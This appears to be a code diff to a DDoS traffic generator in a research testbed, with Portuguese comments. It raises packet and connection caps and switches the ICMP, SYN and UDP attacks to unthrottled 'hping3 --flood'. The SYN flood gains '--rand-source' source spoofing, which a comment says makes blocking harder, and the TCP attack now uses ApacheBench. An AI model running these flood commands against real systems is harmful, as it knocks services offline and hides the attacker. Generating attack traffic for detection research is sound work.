@@ -9,15 +9,16 @@ cenário (`requested`); a ALCANÇADA fica em `delivered_packets` do ground truth
 e `scripts/smoke_v2.py` mede a razão entre as duas antes da coleta.
 """
 
+
 import sys
 
 ATTACK_TYPES = ("ICMP", "SYN", "TCP", "UDP", "HTTP", "POST", "STRESS")
 IOTA_LEVELS = (0.5, 1.0, 2.0, 4.0)
-MAX_PPS = 8000              # teto total de pacotes/s por atacante (limite prático das ferramentas)
+MAX_PPS = 20000             # teto total de pacotes/s por atacante (subido de 8000)
 VOLUMETRIC_BYTES = 1400
-SYN_BASE_PPS = 500
+SYN_BASE_PPS = 2000         # subido de 500: mais pressão de estado no SYN
 BASE_CONNECTIONS = {"TCP": 200, "HTTP": 100, "POST": 100, "STRESS": 200}
-MAX_CONNECTIONS = 800       # abaixo do limite de descritores de arquivo (1024)
+MAX_CONNECTIONS = 1000      # subido de 800; exige `ulimit -n 4096` no shell do ataque
 
 
 def requested(kind, iota, capacity_mbps, victims=1):
@@ -39,16 +40,30 @@ def command(kind, vip, iota, capacity_mbps, victims, tools, body=None):
     """argv do ataque a `vip`. `tools`: caminho de conn_flood.py; `body`: arquivo do POST."""
     kind = kind.upper()
     rate = requested(kind, iota, capacity_mbps, victims)
+
+    # ICMP: troca ping por hping3 --icmp --flood (sem -i, manda o mais rápido possível).
+    # Se precisar manter taxa controlada para o smoke_v2 (delivered/requested),
+    # use: ["hping3", "--icmp", "-d", str(VOLUMETRIC_BYTES),
+    #       "-i", f"u{int(1e6 / rate['pps'])}", vip]
     if kind == "ICMP":
-        return ["ping", "-s", str(VOLUMETRIC_BYTES), "-i", f"{1 / rate['pps']:.6f}", "-q", vip]
+        return ["hping3", "--icmp", "--flood", "-d", str(VOLUMETRIC_BYTES), vip]
+
+    # SYN: --flood + --rand-source (falsifica origem, dificulta bloqueio).
+    # Para manter taxa controlada: troque "--flood" por "-i", f"u{int(1e6 / rate['pps'])}".
     if kind == "SYN":
-        return ["hping3", "-S", "-p", "80", "-i", f"u{int(1e6 / rate['pps'])}", "-q", vip]
+        return ["hping3", "-S", "--flood", "--rand-source", "-p", "80", vip]
+
+    # UDP: --flood no lugar de -i controlado.
     if kind == "UDP":
-        return ["hping3", "--udp", "-p", "80", "-d", str(VOLUMETRIC_BYTES),
-                "-i", f"u{int(1e6 / rate['pps'])}", vip]
+        return ["hping3", "--udp", "--flood", "-p", "80", "-d", str(VOLUMETRIC_BYTES), vip]
+
     n = str(rate["connections"])
+
+    # TCP: troca conn_flood.py (threading Python, limitado pelo GIL) por ab em C
+    # com concorrência n. Se quiser manter conn_flood.py, reverta esta linha.
     if kind == "TCP":
-        return [sys.executable, tools, vip, "80", n]
+        return ["ab", "-q", "-n", "1000000", "-c", n, f"http://{vip}/"]
+
     base = ["ab", "-q", "-n", "1000000", "-c", n]
     if kind == "POST":
         return base + ["-p", str(body), "-T", "application/x-www-form-urlencoded", f"http://{vip}/"]
